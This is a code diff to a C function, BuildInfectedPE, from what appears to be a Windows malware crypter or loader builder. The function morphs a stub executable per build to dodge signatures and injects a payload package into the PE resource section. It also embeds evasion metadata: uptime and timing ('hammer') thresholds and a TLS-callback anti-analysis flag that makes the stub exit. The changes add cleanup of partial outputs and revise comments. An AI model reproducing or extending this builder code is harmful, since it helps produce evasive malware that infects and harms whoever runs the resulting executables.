@@ -95,7 +95,8 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     }
 
     // 2c. Per-build safe PE morph (timestamp, section names, island NOPs).
-    //     After marker patches so morph cannot disturb TLS/ResID tags we just wrote.
+    //     No marker patches exist: TLS is a runtime flag and the RT_RCDATA ID
+    //     is found by enumeration, so morph has no tags to preserve.
     if (!StubMorph_Apply(pStubBuf, stubBufSize)) {
         printf("[!] WARNING: StubMorph_Apply failed — continuing with unmorphed stub\n");
     }
@@ -104,6 +105,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     if (!WriteBufferToFile(outputPath, pStubBuf, stubBufSize)) {
         printf("[!] Error writing output file. Error: %lu\n", GetLastError());
         HeapFree(GetProcessHeap(), 0, pStubBuf);
+        DeleteFileA(outputPath);   /* drop a partially written file */
         return FALSE;
     }
     HeapFree(GetProcessHeap(), 0, pStubBuf);
@@ -116,6 +118,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     BYTE* resPayload = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, totalResourceSize);
     if (!resPayload) {
         printf("[!] Error allocating memory for resource package.\n");
+        DeleteFileA(outputPath);   /* do not leave a stub-only PE behind */
         return FALSE;
     }
 
@@ -160,8 +163,8 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     pMeta->uptime_min   = uptimeMin;
     pMeta->hammer_ms    = hammerMs;
 
-    // OPSEC_FLAG_NO_TLS (bit 3) is embedded for completeness but consumed exclusively
-    // by the stub-patching step above; the Stub never reads it at runtime.
+    // OPSEC_FLAG_NO_TLS (bit 3) is a plain runtime flag: the Stub reads it from
+    // the metadata and exits via Loader_Die(45) when the callback latched a hit.
     pMeta->flags = opsecFlags;
 
     // Per-build magic — XOR of the four key_salt words.
@@ -199,6 +202,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     if (!hUpdate) {
         printf("[!] Failed to open executable for Resource updates. Error: %lu\n", GetLastError());
         HeapFree(GetProcessHeap(), 0, resPayload);
+        DeleteFileA(outputPath);   /* stub-only artifact must not survive */
         return FALSE;
     }
 
@@ -212,6 +216,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
         printf("[!] Failed to inject payload into .rsrc section. Error: %lu\n", GetLastError());
         EndUpdateResourceA(hUpdate, TRUE); // Discard
         HeapFree(GetProcessHeap(), 0, resPayload);
+        DeleteFileA(outputPath);   /* stub-only artifact must not survive */
         return FALSE;
     }
 
@@ -219,6 +224,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     if (!EndUpdateResourceA(hUpdate, FALSE)) {
         printf("[!] Failed to save updated executable. Error: %lu\n", GetLastError());
         HeapFree(GetProcessHeap(), 0, resPayload);
+        DeleteFileA(outputPath);   /* stub-only artifact must not survive */
         return FALSE;
     }
 
